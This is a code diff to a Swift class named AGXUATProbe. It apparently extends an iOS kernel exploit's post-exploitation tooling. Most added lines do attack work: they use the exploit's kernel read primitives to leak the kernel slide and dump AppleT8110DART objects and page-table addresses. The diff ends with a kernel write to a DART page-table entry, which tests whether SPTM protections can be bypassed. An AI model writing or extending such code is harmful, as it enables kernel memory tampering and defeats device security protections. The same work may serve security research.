@@ -108,6 +108,10 @@ final class AGXUATProbe {
 
     private typealias IOServiceMatchingFn = @convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?
     private typealias IOServiceGetMatchingServiceFn = @convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32
+    private typealias IOServiceGetMatchingServicesFn = @convention(c) (UInt32, UnsafeMutableRawPointer?, UnsafeMutablePointer<UInt32>?) -> Int32
+    private typealias IOIteratorNextFn = @convention(c) (UInt32) -> UInt32
+    private typealias IOObjectReleaseFn = @convention(c) (UInt32) -> Int32
+    private typealias IORegistryEntryGetNameFn = @convention(c) (UInt32, UnsafeMutablePointer<CChar>?) -> Int32
     private typealias MachPortKobjectFn = @convention(c) (UInt32, UInt32,
                                                           UnsafeMutablePointer<UInt32>?,
                                                           UnsafeMutablePointer<UInt64>?) -> Int32
@@ -115,6 +119,10 @@ final class AGXUATProbe {
     private var iokitHandle: UnsafeMutableRawPointer?
     private var ioServiceMatching: IOServiceMatchingFn?
     private var ioServiceGetMatchingService: IOServiceGetMatchingServiceFn?
+    private var ioServiceGetMatchingServices: IOServiceGetMatchingServicesFn?
+    private var ioIteratorNext: IOIteratorNextFn?
+    private var ioObjectRelease: IOObjectReleaseFn?
+    private var ioRegistryEntryGetName: IORegistryEntryGetNameFn?
     private var machPortKobject: MachPortKobjectFn?
 
     init(emit: @escaping (String) -> Void) {
@@ -205,6 +213,7 @@ final class AGXUATProbe {
             agxTTBR1Search(a: a, vaA: vaA, mA: K.markerA)
             smartIOProbe()
             smartIOFirmwareSegments()
+            smartIODARTRoute()
             // smartIOFirmwareScan()  // disabled: physmap alias has holes; reading one panics
             emit("DIAG: done")
             return
@@ -1069,11 +1078,88 @@ final class AGXUATProbe {
         for idx in [0, 4] {
             let ap = kread64(segobj &+ UInt64(idx * 8))
             emit(String(format: "SEG: ap[%d]=0x%llx", idx, ap))
-            if isKernelPtr(ap) {
-                dumpWords(ap, 0x40, label: "SEG.ap[\(idx)]")
+            // These values came from a live kernel object; read one qword
+            // directly (isKernelPtr rejects the 0xffffffde... heap range).
+            if plausibleKernelVA(ap) {
+                let q = ds_kread64(ap)
+                emit(String(format: "SEG: ap[%d][0]=0x%llx", idx, q))
             }
         }
+        emit(String(format: "SEG: slide=0x%llx kobjv=0x%llx epv=0x%llx segv=0x%llx",
+                    ds_get_kernel_slide(), ds_kreadptr(kobj), ds_kreadptr(ep), ds_kreadptr(segobj)))
         emit("SEG: done")
+    }
+
+    /// Locate the AppleT8110DART services and dump the SIO DART's instance
+    /// array / page-table VAs. Layout recovered from the kext:
+    ///   +0x9b4 u32 instance count
+    ///   +0xc50     IODARTVMAllocator*
+    ///   +0xc90/94  page-table geometry
+    ///   +0xc98     instance_t[] (stride 0x20); +0x10 = page-table KVA
+    /// Ends with one no-op PTE write to test whether EL1 can write the table
+    /// (SPTM-managed DART tables are expected to fault).
+    private func smartIODARTRoute() {
+        emit("DART: start")
+        guard loadIOKit() else { emit("DART: no IOKit"); return }
+        guard let m = "AppleT8110DART".withCString({ ioServiceMatching?($0) }),
+              let getServices = ioServiceGetMatchingServices else {
+            emit("DART: no iterator fn"); return
+        }
+        var iter: UInt32 = 0
+        guard getServices(0, m, &iter) == 0 else { emit("DART: iterator failed"); return }
+        var seen = 0
+        var candidates: [UInt64] = []
+        while seen < 64 {
+            let svc = ioIteratorNext?(iter) ?? 0
+            if svc == 0 { break }
+            seen += 1
+            var nameBuf = [CChar](repeating: 0, count: 128)
+            _ = ioRegistryEntryGetName?(svc, &nameBuf)
+            let name = nameBuf.withUnsafeBufferPointer { String(cString: $0.baseAddress!) }
+            let kobj = task_get_ipc_port_kobject(ds_get_our_task(), svc)
+            emit(String(format: "DART: svc=0x%x %@ kobj=0x%llx", svc, name, kobj))
+            if isKernelPtr(kobj) {
+                let ninst = kread32(kobj &+ 0x9b4)
+                let arr = kread64(kobj &+ 0xc98)
+                let alloc = kread64(kobj &+ 0xc50)
+                let c90 = kread32(kobj &+ 0xc90)
+                let c94 = kread32(kobj &+ 0xc94)
+                emit(String(format: "DART: ninst=0x%x arr=0x%llx alloc=0x%llx c90=0x%x c94=0x%x",
+                            ninst, arr, alloc, c90, c94))
+                if plausibleKernelVA(arr) && ninst > 0 && ninst < 64 {
+                    for i in 0..<Int(ninst) {
+                        let base = arr &+ UInt64(i * 0x20)
+                        let f0 = kread64(base)
+                        let f1 = kread64(base &+ 8)
+                        let pt = kread64(base &+ 0x10)
+                        let f3 = kread64(base &+ 0x18)
+                        emit(String(format: "DART: i%d [0]=0x%llx [8]=0x%llx pt=0x%llx [18]=0x%llx",
+                                    i, f0, f1, pt, f3))
+                        if plausibleKernelVA(pt) {
+                            rawDumpWords(pt, 0x40, label: "DART.pt\(i)")
+                            if name.contains("sio") { candidates.append(pt) }
+                        }
+                    }
+                }
+            }
+            _ = ioObjectRelease?(svc)
+        }
+        _ = ioObjectRelease?(iter)
+        emit("DART: done services=\(seen) sioTables=\(candidates.count)")
+
+        // No-op write to the first SIO page-table entry. If SPTM owns the
+        // DART tables this raises a write-permission fault (panic); all of
+        // the above is already persisted to the log.
+        for pt in candidates {
+            let orig = kread64(pt)
+            if orig == 0 { continue }
+            emit(String(format: "DART: no-op write pt=0x%llx orig=0x%llx", pt, orig))
+            ds_kwrite64(pt, orig)
+            let back = kread64(pt)
+            emit(String(format: "DART: readback=0x%llx %@", back,
+                        back == orig ? "STUCK" : "REVERTED"))
+            break
+        }
     }
 
     /// Scan the kernel's DRAM alias for the ASCv6 firmware signature. The
@@ -1431,6 +1517,18 @@ final class AGXUATProbe {
         iokitHandle = handle
         ioServiceMatching = unsafeBitCast(m, to: IOServiceMatchingFn.self)
         ioServiceGetMatchingService = unsafeBitCast(g, to: IOServiceGetMatchingServiceFn.self)
+        if let s = dlsym(handle, "IOServiceGetMatchingServices") {
+            ioServiceGetMatchingServices = unsafeBitCast(s, to: IOServiceGetMatchingServicesFn.self)
+        }
+        if let n = dlsym(handle, "IOIteratorNext") {
+            ioIteratorNext = unsafeBitCast(n, to: IOIteratorNextFn.self)
+        }
+        if let r = dlsym(handle, "IOObjectRelease") {
+            ioObjectRelease = unsafeBitCast(r, to: IOObjectReleaseFn.self)
+        }
+        if let nm = dlsym(handle, "IORegistryEntryGetName") {
+            ioRegistryEntryGetName = unsafeBitCast(nm, to: IORegistryEntryGetNameFn.self)
+        }
         return true
     }
 
@@ -1470,6 +1568,24 @@ final class AGXUATProbe {
     private func isKernelPtr(_ value: UInt64) -> Bool {
         // Transplant: the exploit's own validity predicate.
         return ds_isvalid(value)
+    }
+
+    /// Structural kernel-VA test that does not depend on `ds_isvalid` (which
+    /// rejects valid 0xffffffde... heap pointers on this build).
+    private func plausibleKernelVA(_ value: UInt64) -> Bool {
+        (value & 0x7) == 0 &&
+            value >= 0xffff_fe00_0000_0000 &&
+            value < 0xffff_ffff_ffff_ffff
+    }
+
+    private func rawDumpWords(_ addr: UInt64, _ len: Int, label: String) {
+        var d = ""
+        var off = 0
+        while off < len {
+            d += String(format: " %llx", ds_kread64(addr &+ UInt64(off)))
+            off += 8
+        }
+        emit("\(label):\(d)")
     }
 
     private func hex(_ value: UInt64) -> String {
